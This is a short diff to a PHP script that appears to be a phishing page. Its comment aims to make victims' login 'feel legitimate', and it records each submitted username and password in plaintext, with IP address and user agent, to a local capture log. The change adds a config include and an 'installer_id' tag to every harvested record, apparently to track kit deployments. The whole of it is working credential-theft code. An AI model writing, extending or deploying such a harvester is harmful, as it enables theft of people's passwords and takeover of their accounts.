@@ -9,6 +9,9 @@
  *     experience feels legitimate and they can log in "successfully"
  */
 
+require_once __DIR__ . '/bootstrap.php';
+$config = get_config();
+
 $LOG_FILE = __DIR__ . '/captured_log.txt';
 
 if ($_SERVER['REQUEST_METHOD'] === 'POST') {
@@ -17,11 +20,12 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
 
     if ($username !== '' && $password !== '') {
         $entry = [
-            'time'       => date('Y-m-d H:i:s'),
-            'ip'         => $_SERVER['REMOTE_ADDR'] ?? 'unknown',
-            'username'   => $username,
-            'password'   => $password,
-            'user_agent' => $_SERVER['HTTP_USER_AGENT'] ?? 'unknown',
+            'time'         => date('Y-m-d H:i:s'),
+            'installer_id' => $config['installer_id'],
+            'ip'           => $_SERVER['REMOTE_ADDR'] ?? 'unknown',
+            'username'     => $username,
+            'password'     => $password,
+            'user_agent'   => $_SERVER['HTTP_USER_AGENT'] ?? 'unknown',
         ];
         file_put_contents(
             $LOG_FILE,
